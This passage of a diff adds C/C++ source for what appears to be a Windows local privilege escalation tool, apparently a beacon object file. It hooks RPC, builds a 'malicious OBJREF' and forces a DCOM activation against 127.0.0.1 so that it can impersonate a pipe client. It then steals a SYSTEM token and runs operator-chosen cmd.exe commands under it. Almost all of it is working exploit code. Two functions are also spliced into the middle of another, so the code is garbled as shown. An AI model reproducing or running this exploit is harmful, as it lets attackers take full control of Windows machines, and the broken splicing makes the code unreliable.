+						 LOGK( "[*] Find System Token PID:%u\n", (unsigned)pid);
+						 CoTaskMemFree(token_user_buf);
+						 CloseHandle(token);
+						 if (process_handle) CloseHandle(process_handle);
+						 CoTaskMemFree(buf);
+						 RevertToSelf();
+						 CloseHandle(pipe_handle);
+						 return 0;
+					 }
+				 }
+				 CoTaskMemFree(token_user_buf);
+				 CloseHandle(token);
+				 if (dup) CloseHandle(dup);
+			 }
+			 if (process_handle) CloseHandle(process_handle);
+		 }
+		 if (buf) CoTaskMemFree(buf);
+	 }
+	 printf( "[!] SYSTEM token search failed\n");
+	 RevertToSelf();
+	 CloseHandle(pipe_handle);
+	 return 0;
+ }
+ 
+ /* Minimal IUnknown for CreateObjrefMoniker */
+ static ULONG WINAPI fake_AddRef(IUnknown* This) { return 1; }
+ static ULONG WINAPI fake_Release(IUnknown* This) { return 1; }
+ static HRESULT WINAPI fake_QueryInterface(IUnknown* This, REFIID riid, void** ppv) {
+	 static const GUID IID_IUnknown_local = {0,0,0,{0xC0,0,0,0,0,0,0,0x46}};
+	 if (IsEqualIID(riid, IID_IUnknown_local)) {
+		 *ppv = This;
+		 return 0; /* S_OK */
+	 }
+	 *ppv = NULL;
+	 return (HRESULT)0x80004002; /* E_NOINTERFACE */
+ }
+ /* Initialized at runtime to avoid BOF relocation issues with static fn-ptr inits */
+ typedef struct {
+	 HRESULT (WINAPI *QueryInterface)(IUnknown*, REFIID, void**);
+	 ULONG (WINAPI *AddRef)(IUnknown*);
+	 ULONG (WINAPI *Release)(IUnknown*);
+ } IUnknownVtbl;
+ static IUnknownVtbl fake_vtbl;
+ typedef struct {
+	 IUnknownVtbl* lpVtbl;
+ } FakeUnknown;
+ static FakeUnknown fake_unknown;
+ 
+ /* IStream vtable definition */
+ typedef struct IStreamVtbl {
+	 HRESULT (WINAPI *QueryInterface)(IStream*, REFIID, void**);
+	 ULONG (WINAPI *AddRef)(IStream*);
+	 ULONG (WINAPI *Release)(IStream*);
+	 HRESULT (WINAPI *Read)(IStream*, void*, ULONG, ULONG*);
+	 HRESULT (WINAPI *Write)(IStream*, const void*, ULONG, ULONG*);
+	 HRESULT (WINAPI *Seek)(IStream*, LARGE_INTEGER, DWORD, ULARGE_INTEGER*);
+	 HRESULT (WINAPI *SetSize)(IStream*, ULARGE_INTEGER);
+	 HRESULT (WINAPI *CopyTo)(IStream*, IStream*, ULARGE_INTEGER, ULARGE_INTEGER*, ULARGE_INTEGER*);
+	 HRESULT (WINAPI *Commit)(IStream*, DWORD);
+	 HRESULT (WINAPI *Revert)(IStream*);
+	 HRESULT (WINAPI *LockRegion)(IStream*, ULARGE_INTEGER, ULARGE_INTEGER, DWORD);
+	 HRESULT (WINAPI *UnlockRegion)(IStream*, ULARGE_INTEGER, ULARGE_INTEGER, DWORD);
+	 HRESULT (WINAPI *Stat)(IStream*, STATSTG*, DWORD);
+	 HRESULT (WINAPI *Clone)(IStream*, IStream**);
+ } IStreamVtbl;
+ 
+ /* IStream over buffer for CoUnmarshalInterface */
+ typedef struct {
+	 IStreamVtbl* vtbl;
+	 unsigned char* data;
+	 size_t size;
+	 size_t pos;
+ } BufferStream;
+ 
+ static HRESULT WINAPI bufstream_QueryInterface(IStream* This, REFIID riid, void** ppv) {
+	 if (IsEqualIID(riid, IID_IUnknown) || IsEqualIID(riid, IID_IStream)) { *ppv = This; return 0; }
+	 *ppv = NULL; return -1;
+ }
+ static ULONG WINAPI bufstream_AddRef(IStream* This) { return 1; }
+ static ULONG WINAPI bufstream_Release(IStream* This) { return 1; }
+ static HRESULT WINAPI bufstream_Read(IStream* This, void* pv, ULONG cb, ULONG* pcbRead) {
+	 BufferStream* s = (BufferStream*)This;
+	 ULONG to_read = (cb < (ULONG)(s->size - s->pos)) ? cb : (ULONG)(s->size - s->pos);
+	 if (to_read) memcpy(pv, s->data + s->pos, to_read);
+	 s->pos += to_read;
+	 if (pcbRead) *pcbRead = to_read;
+	 return 0;
+ }
+ static HRESULT WINAPI bufstream_Seek(IStream* This, LARGE_INTEGER dlibMove, DWORD dwOrigin, ULARGE_INTEGER* plibNewPosition) {
+	 BufferStream* s = (BufferStream*)This;
+	 LONGLONG newpos = (LONGLONG)s->pos;
+	 if (dwOrigin == 0) newpos = dlibMove.QuadPart;
+	 else if (dwOrigin == 1) newpos += dlibMove.QuadPart;
+	 else if (dwOrigin == 2) newpos = (LONGLONG)s->size + dlibMove.QuadPart;
+	 if (newpos < 0) newpos = 0;
+	 if (newpos > (LONGLONG)s->size) newpos = (LONGLONG)s->size;
+	 s->pos = (size_t)newpos;
+	 if (plibNewPosition) plibNewPosition->QuadPart = (ULONGLONG)s->pos;
+	 return 0;
+ }
+ static HRESULT WINAPI bufstream_Stat(IStream* This, STATSTG* pstatstg, DWORD grfStatFlag) {
+	 BufferStream* s = (BufferStream*)This;
+	 memset(pstatstg, 0, sizeof(*pstatstg));
+	 pstatstg->cbSize.QuadPart = (ULONGLONG)s->size;
+	 return 0;
+ }
+ static HRESULT WINAPI bufstream_Clone(IStream* This, IStream** ppstm) { return -1; }
+ static HRESULT WINAPI bufstream_CopyTo(IStream* This, IStream* pstm, ULARGE_INTEGER cb, ULARGE_INTEGER* pcbRead, ULARGE_INTEGER* pcbWritten) { return -1; }
+ static HRESULT WINAPI bufstream_Commit(IStream* This, DWORD grfCommitFlags) { return 0; }
+ static HRESULT WINAPI bufstream_Revert(IStream* This) { return -1; }
+ static HRESULT WINAPI bufstream_LockRegion(IStream* This, ULARGE_INTEGER libOffset, ULARGE_INTEGER cb, DWORD dwLockType) { return -1; }
+ static HRESULT WINAPI bufstream_UnlockRegion(IStream* This, ULARGE_INTEGER libOffset, ULARGE_INTEGER cb, DWORD dwLockType) { return -1; }
+ static HRESULT WINAPI bufstream_SetSize(IStream* This, ULARGE_INTEGER libNewSize) { return -1; }
+ static HRESULT WINAPI bufstream_Write(IStream* This, const void* pv, ULONG cb, ULONG* pcbWritten) { return -1; }
+ 
+ /* Initialized at runtime to avoid BOF relocation issues with static fn-ptr inits */
+ static IStreamVtbl bufstream_vtbl;
+ 
+ /* Base64 decode — handles padding, whitespace, and rejects all other non-alphabet chars */
+ static int b64_char_val(unsigned char c)
+ {
+	 if (c >= 'A' && c <= 'Z') return c - 'A';
+	 if (c >= 'a' && c <= 'z') return c - 'a' + 26;
+	 if (c >= '0' && c <= '9') return c - '0' + 52;
+	 if (c == '+') return 62;
+	 if (c == '/') return 63;
+	 return -1;
+ }
+ 
+ static size_t b64_decode(const char* in, unsigned char* out, size_t out_max)
+ {
+	 size_t n = 0;
+	 int acc = 0, bits = 0, v;
+	 unsigned char c;
+ 
+	 while ((c = (unsigned char)*in++) != '\0') {
+		 if (c == '=') break;
+		 if (c == ' ' || c == '\t' || c == '\r' || c == '\n') continue;
+		 v = b64_char_val(c);
+		 if (v < 0) continue;
+		 acc = (acc << 6) | v;
+		 bits += 6;
+		 if (bits >= 8) {
+			 bits -= 8;
+			 if (n < out_max) out[n++] = (unsigned char)(acc >> bits);
+		 }
+	 }
+	 return n;
+ }
+ 
+ /* ObjRef parse: read Flags, PublicRefs, OXID, OID, IPID from STDOBJREF */
+ static void objref_parse_standard(const unsigned char* p, size_t len, ULONG* flags, ULONG* public_refs, ULONGLONG* oxid, ULONGLONG* oid, unsigned char* ipid)
+ {
+	 if (len < 8+8+16) return;
+	 if (flags) *flags = *(ULONG*)(p + 0);
+	 if (public_refs) *public_refs = *(ULONG*)(p + 4);
+	 if (oxid) *oxid = *(ULONGLONG*)(p + 8);
+	 if (oid) *oid  = *(ULONGLONG*)(p + 16);
+	 if (ipid) memcpy(ipid, p + 24, 16);
+ }
+ 
+ /* Build malicious ObjRef (IID_IUnknown, Standard with DualStringArray: EPM_PROTOCOL_TCP "127.0.0.1", Security 0xa 0xffff null) */
+ static size_t build_objref(unsigned char* out, size_t out_max, ULONG flags, ULONG public_refs, ULONGLONG oxid, ULONGLONG oid, const unsigned char* ipid)
+ {
+	 /* StringBinding: TowerID 0x0007, "127.0.0.1\0\0" (Unicode) */
+	 /* SecurityBinding: 0x000a, 0xffff, "\0\0" */
+	 static const WCHAR binding[] = L"127.0.0.1";
+	 size_t sb_len = 2 + sizeof(binding) + sizeof(WCHAR); /* towerid + string\0 + extra \0 */
+	 size_t sec_len = 2 + 2 + 4; /* AuthnSvc, AuthzSvc, null null */
+	 size_t dual_len = (sb_len + sec_len) / 2;
+	 unsigned char* p = out;
+	 static const unsigned char IID_IUnknown[16] = {0,0,0,0,0,0,0,0,0xc0,0,0,0,0,0,0,0x46};
+ 
+	 if (out_max < 4+4+16 + 4+4+8+8+16 + 2+2+sb_len+sec_len) return 0;
+	 *(ULONG*)(p) = OBJREF_SIGNATURE; p += 4;
+	 *(ULONG*)(p) = 1; p += 4;
+	 memcpy(p, IID_IUnknown, 16); p += 16;
+	 *(ULONG*)(p) = flags; p += 4;
+	 *(ULONG*)(p) = public_refs; p += 4;
+	 *(ULONGLONG*)(p) = oxid; p += 8;
+	 *(ULONGLONG*)(p) = oid; p += 8;
+	 memcpy(p, ipid, 16); p += 16;
+	 *(USHORT*)(p) = (USHORT)dual_len; p += 2;
+	 *(USHORT*)(p) = (USHORT)(sb_len/2); p += 2;
+	 *(USHORT*)(p) = EPM_PROTOCOL_TCP; p += 2;
+	 for (size_t i = 0; binding[i]; i++) { *(USHORT*)(p) = (USHORT)binding[i]; p += 2; }
+	 *(USHORT*)(p) = 0; p += 2;
+	 *(USHORT*)(p) = 0; p += 2;
+	 *(USHORT*)(p) = 0x0a; p += 2;
+	 *(USHORT*)(p) = 0xffff; p += 2;
+	 *(USHORT*)(p) = 0; p += 2;
+	 *(USHORT*)(p) = 0; p += 2;
+	 return (size_t)(p - out);
+ }
+ 
+ /* Pre-built malicious objref — populated before hook is installed */
+ static unsigned char g_malicious_buf[512];
+ static size_t        g_malicious_len = 0;
+ 
+ /* Phase 1: build the malicious OBJREF. Call BEFORE hook_rpc(). */
+ static int prepare_objref(void)
+ {
+	 IBindCtx* pbc = NULL;
+	 IMoniker* pmk = NULL;
+	 WCHAR* display_name = NULL;
+	 unsigned char objref_buf[512];
+	 size_t objref_len;
+	 ULONG std_flags = 0;
+	 ULONG std_public_refs = 0;
+	 ULONGLONG oxid, oid;
+	 unsigned char ipid[16];
+	 HRESULT hr;
+ 
+	LOGI( "[*] prepare: CreateBindCtx\n");
+	 if (CreateBindCtx(0, &pbc) != 0 || !pbc) {
+		 printf( "[!] prepare: CreateBindCtx failed\n");
+		 return -1;
+	 }
+	LOGI( "[*] prepare: CreateObjrefMoniker\n");
+	 if (CreateObjrefMoniker((IUnknown*)&fake_unknown, &pmk) != 0 || !pmk) {
+		 printf( "[!] prepare: CreateObjrefMoniker failed\n");
+		 pbc->Release();
+		 return -1;
+	 }
+	LOGI( "[*] prepare: GetDisplayName\n");
+	 hr = pmk->GetDisplayName(pbc, NULL, &display_name);
+	 pmk->Release();
+	 pbc->Release();
+	 if (hr != 0 || !display_name) {
+		 printf( "[!] prepare: GetDisplayName failed hr=0x%08x\n", (unsigned)hr);
+		 return -1;
+	 }
+	LOGI( "[*] prepare: decoding objref\n");
+	 {
+		 WCHAR* d = display_name;
+		 while (*d == L'o' || *d == L'b' || *d == L'j' || *d == L'r' || *d == L'e' || *d == L'f' || *d == L':') d++;
+		 char b64[384];
+		 size_t j = 0;
+		 while (j < 380 && *d) {
+			 if (*d != L':') b64[j++] = (char)(*d & 0xff);
+			 d++;
+		 }
+		 b64[j] = '\0';
+		 objref_len = b64_decode(b64, objref_buf, sizeof(objref_buf));
+		 CoTaskMemFree(display_name);
+	 }
+	 if (objref_len < 4+4+16+4+4+8+8+16) {
+		 printf( "[!] prepare: objref too short (%llu bytes)\n", (unsigned long long)objref_len);
+		 return -1;
+	 }
+	LOGI( "[*] prepare: building malicious objref\n");
+	 objref_parse_standard(objref_buf + 4+4+16, objref_len - (4+4+16), &std_flags, &std_public_refs, &oxid, &oid, ipid);
+	LOGI( "[*] DCOM obj OXID: 0x%llx\n", (unsigned long long)oxid);
+	LOGI( "[*] DCOM obj OID: 0x%llx\n", (unsigned long long)oid);
+	LOGI( "[*] DCOM obj Flags: 0x%lx\n", (unsigned long)std_flags);
+	LOGI( "[*] DCOM obj PublicRefs: 0x%lx\n", (unsigned long)std_public_refs);
+	 g_malicious_len = build_objref(g_malicious_buf, sizeof(g_malicious_buf), std_flags, std_public_refs, oxid, oid, ipid);
+	 if (!g_malicious_len) {
+		 printf( "[!] prepare: build_objref failed\n");
+		 return -1;
+	 }
+	LOGI( "[*] prepare: objref ready (%llu bytes)\n", (unsigned long long)g_malicious_len);
+	 return 0;
+ }
+ 
+ static void trigger_fallback_unmarshal(void)
+ {
+	 BufferStream stream_impl;
+	 IStream* pstm = (IStream*)&stream_impl;
+	 void* ppv = NULL;
+	 HRESULT hr;
+	 static const GUID IID_IUnknown = {0,0,0,{0xC0,0,0,0,0,0,0,0x46}};
+ 
+	 if (pipe_connected || !g_malicious_len)
+		 return;
+ 
+	LOGI( "[*] fire: fallback CoUnmarshalInterface (objref len=%llu)\n", (unsigned long long)g_malicious_len);
+	 stream_impl.vtbl = &bufstream_vtbl;
+	 stream_impl.data = g_malicious_buf;
+	 stream_impl.size = g_malicious_len;
+	 stream_impl.pos  = 0;
+	 hr = CoUnmarshalInterface(pstm, IID_IUnknown, &ppv);
+	LOGI( "[*] fire: CoUnmarshalInterface hr=0x%08x\n", (unsigned)hr);
+	if (FAILED(hr))
+		 LOGI( "[*] fire: CoUnmarshalInterface failed with pipe_connected=%d\n",
+					  pipe_connected);
+	 if (ppv) {
+		 ((IUnknown*)ppv)->Release();
+	 }
+ }
+ 
+ static void trigger_with_fallbacks(void)
+ {
+	 trigger_fallback_unmarshal();
+	if (!pipe_connected)
+		 LOGI( "[*] fire: no pipe connection after fallback attempt\n");
+ }
+ 
+/* Minimal IClassFactory for CoRegisterClassObject trigger */
+class FakeClassFactory : public IClassFactory {
+public:
+	HRESULT STDMETHODCALLTYPE QueryInterface(REFIID riid, void** ppv) override {
+		static const GUID IID_IUnknown_cf   = {0,0,0,{0xC0,0,0,0,0,0,0,0x46}};
+		static const GUID IID_IClassFactory_local = {0x00000001,0,0,{0xC0,0,0,0,0,0,0,0x46}};
+		if (IsEqualIID(riid, IID_IUnknown_cf) || IsEqualIID(riid, IID_IClassFactory_local)) {
+			*ppv = this;
+			return 0;
+		}
+		*ppv = NULL;
+		return (HRESULT)0x80004002;
+	}
+	ULONG STDMETHODCALLTYPE AddRef() override { return 1; }
+	ULONG STDMETHODCALLTYPE Release() override { return 1; }
+	HRESULT STDMETHODCALLTYPE CreateInstance(IUnknown* pOuter, REFIID riid, void** ppv) override {
+		(void)pOuter;
+		(void)riid;
+		*ppv = NULL;
+		return (HRESULT)0x80004002;
+	}
+	HRESULT STDMETHODCALLTYPE LockServer(BOOL fLock) override {
+		(void)fLock;
+		return 0;
+	}
+};
+static FakeClassFactory fake_cf;
+ 
+ /* Phase 2: register a fake COM class to force RPCSS to call UseProtseq on our process.
+	Fallback to CoUnmarshalInterface if no pipe connection after that. */
+ static int fire_trigger(void)
+ {
+	 DWORD cookie = 0;
+	 HRESULT hr;
+ 
+	 LOGI( "[*] fire: CoRegisterClassObject\n");
+	 hr = CoRegisterClassObject(
+		 trigger_clsid,
+		 (IUnknown*)&fake_cf,
+		 4,   /* CLSCTX_LOCAL_SERVER */
+		 1,   /* REGCLS_MULTIPLEUSE */
+		 &cookie);
+	 LOGI( "[*] fire: CoRegisterClassObject hr=0x%08x cookie=%lu\n", (unsigned)hr, (unsigned long)cookie);
+ 
+	 if (SUCCEEDED(hr) && cookie) {
+		 Sleep(2000);
+		 CoRevokeClassObject(cookie);
+		 LOGI( "[*] fire: CoRevokeClassObject done, pipe_connected=%d\n", pipe_connected);
+	 }
+ 
+	 trigger_with_fallbacks();
+	 return 0;
+ }
+ 
+ /* Thread that registers our fake COM class then performs a native COM activation
+	against 127.0.0.1. RPCSS brokers the cross-process activation and must call
+	UseProtseq on OUR ORCB to configure the transport — that fires our hook. */
+ static DWORD WINAPI fire_trigger_thread(LPVOID unused)
+ {
+	 static const GUID IID_IUnknown_local = {0,0,0,{0xC0,0,0,0,0,0,0,0x46}};
+	 static WCHAR remote_server[] = L"127.0.0.1";
+	 HRESULT hr;
+	 DWORD cookie = 0;
+	 COSERVERINFO server_info;
+	 MULTI_QI qi;
+	 (void)unused;
+ 
+	 hr = CoInitializeEx(NULL, 0);
+	 log_hr_status("trigger thread: CoInitializeEx", hr);
+ 
+	 if (SUCCEEDED(hr) || hr == (HRESULT)0x00000001) {
+		 if (!g_malicious_len) {
+			 if (prepare_objref() != 0)
+				 printf( "[!] trigger thread: prepare_objref failed\n");
+		 }
+ 
+		 /* Register so RPCSS knows we are the server for this CLSID */
+		 hr = CoRegisterClassObject(trigger_clsid, (IUnknown*)&fake_cf,
+										 4 /*CLSCTX_LOCAL_SERVER*/, 1 /*REGCLS_MULTIPLEUSE*/, &cookie);
+		 LOGI( "[*] trigger thread: CoRegisterClassObject hr=0x%08x cookie=%lu clsid=%ls\n",
+					  (unsigned)hr, (unsigned long)cookie, trigger_clsid_w);
+ 
+		 if (SUCCEEDED(hr) && cookie) {
+			 /* Native remote activation via RPCSS. This keeps the trigger in WinAPI
+				instead of shelling out to PowerShell. */
+			 memset(&server_info, 0, sizeof(server_info));
+			 server_info.pwszName = remote_server;
+			 memset(&qi, 0, sizeof(qi));
+			 qi.pIID = (IID*)&IID_IUnknown_local;
+			 hr = CoCreateInstanceEx(trigger_clsid, NULL,
+										  CLSCTX_REMOTE_SERVER, &server_info, 1, &qi);
+			 LOGI(
+						  "[*] trigger thread: CoCreateInstanceEx hr=0x%08x qi.hr=0x%08x server=%ls\n",
+						  (unsigned)hr, (unsigned)qi.hr, remote_server);
+			 if (qi.pItf) {
+				 ((IUnknown*)qi.pItf)->Release();
+				 qi.pItf = NULL;
+			 }
+ 
+			 Sleep(5000); /* wait for RPCSS to broker activation and react */
+			 LOGI( "[*] trigger thread: post-launch pipe_connected=%d\n",
+						  pipe_connected);
+			 trigger_with_fallbacks();
+			 CoRevokeClassObject(cookie);
+		 } else {
+			 trigger_with_fallbacks();
+		 }
+		 CoUninitialize();
+	 } else {
+		 printf( "[!] trigger thread: CoInitializeEx failed hr=0x%08x, skipping trigger\n", (unsigned)hr);
+	 }
+	LOGI( "[*] trigger thread: done, pipe_connected=%d\n", pipe_connected);
+	 return 0;
+ }
+ 
+ /* Build lpCommandLine as: "<sysdir>\cmd.exe /c <cmd_ansi>"
+	Using the full path avoids PATH-lookup failures under alternate tokens.
+	lpApplicationName is left NULL so the full path in lpCommandLine resolves it directly. */
+ static void create_process_read_out(HANDLE token, const char* cmd_ansi, int cmd_ansi_len)
+ {
+	 SECURITY_ATTRIBUTES sa = { sizeof(sa), NULL, TRUE };
+	 HANDLE hRead = NULL, hWrite = NULL;
+	 STARTUPINFOW si = {0};
+	 PROCESS_INFORMATION pi = {0};
+	 HANDLE primary = NULL;
+	 WCHAR cmdline[2048];
+	 UINT i = 0;
+	 BOOL capture_output = TRUE;
+	 /* Last-resort default — built from char literals (no .rodata dependency). */
+	 char fallback_cmd[] = {'w','h','o','a','m','i','\0'};
+	 if (!cmd_ansi || cmd_ansi_len <= 0 || (unsigned char)cmd_ansi[0] < 0x20) {
+		 cmd_ansi     = fallback_cmd;
+		 cmd_ansi_len = 6;
+	 }
+ 
+	 /* Prepend "<sysdir>\cmd.exe /c " to the user command so the full executable
+		path is in lpCommandLine — no PATH lookup, works under any token. */
+	 {
+		 WCHAR sysdir[MAX_PATH];
+		 UINT n = GetSystemDirectoryW(sysdir, MAX_PATH);
+		 if (n > 0 && n < MAX_PATH - 12) {
+			 UINT j;
+			 for (j = 0; j < n; j++) cmdline[j] = sysdir[j];
+			 i = j;
+			 if (cmdline[i - 1] != L'\\') cmdline[i++] = L'\\';
+			 cmdline[i++]=L'c'; cmdline[i++]=L'm'; cmdline[i++]=L'd';
+			 cmdline[i++]=L'.'; cmdline[i++]=L'e'; cmdline[i++]=L'x';
+			 cmdline[i++]=L'e'; cmdline[i++]=L' ';
+		 }
+		 /* If user command already starts with "cmd " strip it to avoid "cmd.exe /c cmd /c ..."
+			being passed (still works either way, but this is cleaner). */
+		 {
+			 const char* p = cmd_ansi;
+			 int l = cmd_ansi_len;
+			 if (l >= 4 &&
+				 (p[0]=='c'||p[0]=='C') && (p[1]=='m'||p[1]=='M') &&
+				 (p[2]=='d'||p[2]=='D') && p[3]==' ') {
+				 /* "cmd " -> skip and use the rest ("/c ...") */
+				 p += 4; l -= 4;
+			 } else {
+				 /* bare command: prepend "/c " */
+				 cmdline[i++]=L'/'; cmdline[i++]=L'c'; cmdline[i++]=L' ';
+			 }
+			 int wlen = MultiByteToWideChar(CP_UTF8, 0, p, l, cmdline + i, (int)(2046 - i));
+			 if (wlen <= 0)
+				 wlen = MultiByteToWideChar(CP_ACP, 0, p, l, cmdline + i, (int)(2046 - i));
+			 if (wlen > 0) i += (UINT)wlen;
+		 }
+		 cmdline[i] = L'\0';
+	 }
+ 
+	 si.cb = sizeof(si);
+	 if (capture_output) {
+		 if (!CreatePipe(&hRead, &hWrite, &sa, 8196)) {
+			 printf( "[!] CreatePipe failed\n");
+			 return;
+		 }
+		 si.hStdOutput = hWrite;
+		 si.hStdError  = hWrite;
+		 si.hStdInput  = NULL;
+		 si.dwFlags    = Chien_STARTF_USESTDHANDLES;
+		 /* Only the write end needs to be inheritable; keep read end non-inheritable. */
+		 SetHandleInformation(hWrite, Chien_HANDLE_FLAG_INHERIT, Chien_HANDLE_FLAG_INHERIT);
+		 SetHandleInformation(hRead,  Chien_HANDLE_FLAG_INHERIT, 0);
+	 }
+ 
+	 {
+
+static void resolve_command_and_pipe(char* args, int length, char** out_cmd, int* out_cmd_len, char** out_pipe, int* out_pipe_len)
+{
+	char* cmd_str = NULL;
+	int cmd_len = 0;
+	char* pipe_name = NULL;
+	int pipe_len = 0;
+	int cmd_is_option_only = 0;
+	char default_cmd[] = {'c','m','d',' ','/',  'c',' ','w','h','o','a','m','i','\0'};
+
+	if (out_cmd) *out_cmd = NULL;
+	if (out_cmd_len) *out_cmd_len = 0;
+	if (out_pipe) *out_pipe = NULL;
+	if (out_pipe_len) *out_pipe_len = 0;
+
+	parse_args_text(args, length, &cmd_str, &cmd_len, &pipe_name, &pipe_len);
+	if (!pipe_name || pipe_len <= 0) {
+		pipe_name = NULL;
+		pipe_len = 0;
+	}
+	if (cmd_str && cmd_len > 0 &&
+		cmd_str[0]=='n' && cmd_str[1]=='u' && cmd_str[2]=='l' && cmd_str[3]=='l' &&
+		(cmd_len == 4 || (cmd_len == 5 && cmd_str[4] == '\0'))) {
+		cmd_str = NULL;
+		cmd_len = 0;
+	}
+	if ((!pipe_name || pipe_len <= 0) && cmd_str && cmd_len > 0) {
+		char* parsed_cmd = NULL;
+		int parsed_cmd_len = 0;
+		char* parsed_pipe = NULL;
+		int parsed_pipe_len = 0;
+		parse_command_and_pipe_text(cmd_str, cmd_len, &parsed_cmd, &parsed_cmd_len, &parsed_pipe, &parsed_pipe_len);
+		if (parsed_pipe && parsed_pipe_len > 0) {
+			pipe_name = parsed_pipe;
+			pipe_len = parsed_pipe_len;
+			cmd_str = parsed_cmd;
+			cmd_len = parsed_cmd_len;
+		}
+	}
+	if (cmd_str && cmd_len > 0 &&
+		(ascii_token_equals(cmd_str, cmd_len, "-pipe") ||
+		 ascii_token_equals(cmd_str, cmd_len, "-cmd"))) {
+		cmd_is_option_only = 1;
+	}
+	if (args && length > 0 && ((!cmd_str || cmd_len <= 0) || cmd_is_option_only)) {
+		char* p = args;
+		int l = length;
+		int k;
+		char* raw_cmd = NULL;
+		int raw_cmd_len = 0;
+		while (l > 0 && (*p == ' ' || *p == '\t')) { p++; l--; }
+		if (l > 5 && p[0]=='-' && p[1]=='c' && p[2]=='m' && p[3]=='d' && p[4]==' ') {
+			p += 5; l -= 5;
+			while (l > 0 && (*p == ' ' || *p == '\t')) { p++; l--; }
+		}
+		while (l > 0 && (p[l-1] == '\0' || p[l-1] == ' ' || p[l-1] == '\t' || p[l-1] == '\r' || p[l-1] == '\n')) l--;
+		if (l == 4 &&
+			(p[0] == 'n' || p[0] == 'N') &&
+			(p[1] == 'u' || p[1] == 'U') &&
+			(p[2] == 'l' || p[2] == 'L') &&
+			(p[3] == 'l' || p[3] == 'L')) {
+			l = 0;
+		}
+		if (l > 0) { raw_cmd = p; raw_cmd_len = l; }
+		for (k = 0; k + 6 < l; k++) {
+			if (p[k] == '-' && p[k+1] == 'p' && p[k+2] == 'i' && p[k+3] == 'p' && p[k+4] == 'e' &&
+				(p[k+5] == ' ' || p[k+5] == '\t')) {
+				char* q = p + k + 6;
+				int m = l - (k + 6);
+				while (m > 0 && (*q == ' ' || *q == '\t')) { q++; m--; }
+				while (m > 0 && (q[m-1] == '\0' || q[m-1] == ' ' || q[m-1] == '\t' || q[m-1] == '\r' || q[m-1] == '\n')) m--;
+				if (m > 0) { pipe_name = q; pipe_len = m; }
+				break;
+			}
+		}
+		if (!cmd_str || cmd_len <= 0 || cmd_is_option_only) {
+			if (raw_cmd_len > 0) {
+				cmd_str = raw_cmd;
+				cmd_len = raw_cmd_len;
+			} else {
+				cmd_str = NULL;
+				cmd_len = 0;
+			}
+		}
+	}
+	if (!cmd_str || cmd_len <= 0) {
+		cmd_str = (char*)default_cmd;
+		cmd_len = (int)sizeof(default_cmd) - 1;
+	}
+	if (cmd_str && cmd_len > 0) {
+		while (cmd_len > 0 &&
+		       (cmd_str[0] == ' ' || cmd_str[0] == '\t' || cmd_str[0] == '\r' || cmd_str[0] == '\n')) {
+			cmd_str++;
+			cmd_len--;
+		}
+		while (cmd_len > 0 &&
+		       (cmd_str[cmd_len - 1] == '\0' || cmd_str[cmd_len - 1] == ' ' ||
+				cmd_str[cmd_len - 1] == '\t' || cmd_str[cmd_len - 1] == '\r' ||
+				cmd_str[cmd_len - 1] == '\n')) {
+			cmd_len--;
+		}
+		while (cmd_len >= 2 &&
+		       ((cmd_str[0] == '"'  && cmd_str[cmd_len - 1] == '"') ||
+				(cmd_str[0] == '\'' && cmd_str[cmd_len - 1] == '\''))) {
+			cmd_str++;
+			cmd_len -= 2;
+			while (cmd_len > 0 &&
+			       (cmd_str[0] == ' ' || cmd_str[0] == '\t' || cmd_str[0] == '\r' || cmd_str[0] == '\n')) {
+				cmd_str++;
+				cmd_len--;
+			}
+			while (cmd_len > 0 &&
+			       (cmd_str[cmd_len - 1] == '\0' || cmd_str[cmd_len - 1] == ' ' ||
+					cmd_str[cmd_len - 1] == '\t' || cmd_str[cmd_len - 1] == '\r' ||
+					cmd_str[cmd_len - 1] == '\n')) {
+				cmd_len--;
+			}
+		}
+	}
+	if (!cmd_str || cmd_len <= 0) {
+		cmd_str = (char*)default_cmd;
+		cmd_len = (int)sizeof(default_cmd) - 1;
+	}
+	if (pipe_name && pipe_len > 0) {
+		while (pipe_len > 0 &&
+		       (pipe_name[0] == ' ' || pipe_name[0] == '\t' || pipe_name[0] == '\r' || pipe_name[0] == '\n')) {
+			pipe_name++;
+			pipe_len--;
+		}
+		while (pipe_len > 0 &&
+		       (pipe_name[pipe_len - 1] == '\0' || pipe_name[pipe_len - 1] == ' ' ||
+				pipe_name[pipe_len - 1] == '\t' || pipe_name[pipe_len - 1] == '\r' ||
+				pipe_name[pipe_len - 1] == '\n')) {
+			pipe_len--;
+		}
+		while (pipe_len >= 2 &&
+		       ((pipe_name[0] == '"'  && pipe_name[pipe_len - 1] == '"') ||
+				(pipe_name[0] == '\'' && pipe_name[pipe_len - 1] == '\''))) {
+			pipe_name++;
+			pipe_len -= 2;
+		}
+		if (pipe_len == 4 &&
+			(pipe_name[0] == 'n' || pipe_name[0] == 'N') &&
+			(pipe_name[1] == 'u' || pipe_name[1] == 'U') &&
+			(pipe_name[2] == 'l' || pipe_name[2] == 'L') &&
+			(pipe_name[3] == 'l' || pipe_name[3] == 'L')) {
+			pipe_name = NULL;
+			pipe_len = 0;
+		}
+	}
+	if (cmd_str && cmd_len > 0 && ascii_token_equals(cmd_str, cmd_len, "-pipe")) {
+		cmd_str = (char*)default_cmd;
+		cmd_len = (int)sizeof(default_cmd) - 1;
+	}
+	if (cmd_len == 5 &&
+		(cmd_str[0] == 't' || cmd_str[0] == 'T') &&
+		(cmd_str[1] == 'o' || cmd_str[1] == 'O') &&
+		(cmd_str[2] == 'k' || cmd_str[2] == 'K') &&
+		(cmd_str[3] == 'e' || cmd_str[3] == 'E') &&
+		(cmd_str[4] == 'n' || cmd_str[4] == 'N')) {
+		cmd_str = (char*)default_cmd;
+		cmd_len = (int)sizeof(default_cmd) - 1;
+	}
+
+	if (out_cmd) *out_cmd = cmd_str;
+	if (out_cmd_len) *out_cmd_len = cmd_len;
+	if (out_pipe) *out_pipe = pipe_name;
+	if (out_pipe_len) *out_pipe_len = pipe_len;
+}
+
+static void print_parsed_args(char* args, int length)
+{
+	char* cmd_str = NULL;
+	int cmd_len = 0;
+	char* pipe_name = NULL;
+	int pipe_len = 0;
+
+	resolve_command_and_pipe(args, length, &cmd_str, &cmd_len, &pipe_name, &pipe_len);
+	printf("cmd=%.*s\n", cmd_len, cmd_str ? cmd_str : "");
+	if (pipe_name && pipe_len > 0)
+		printf("pipe=%.*s\n", pipe_len, pipe_name);
+	else
+		printf("pipe=<default>\n");
+}
+		 DWORD ret_len = 0;
+		 GetTokenInformation(token, TokenType, NULL, 0, &ret_len);
+		 if (ret_len) {
+			 DWORD type_buf = 0;
+			 GetTokenInformation(token, TokenType, &type_buf, sizeof(type_buf), &ret_len);
+			 if (type_buf != Chien_TokenPrimary) {
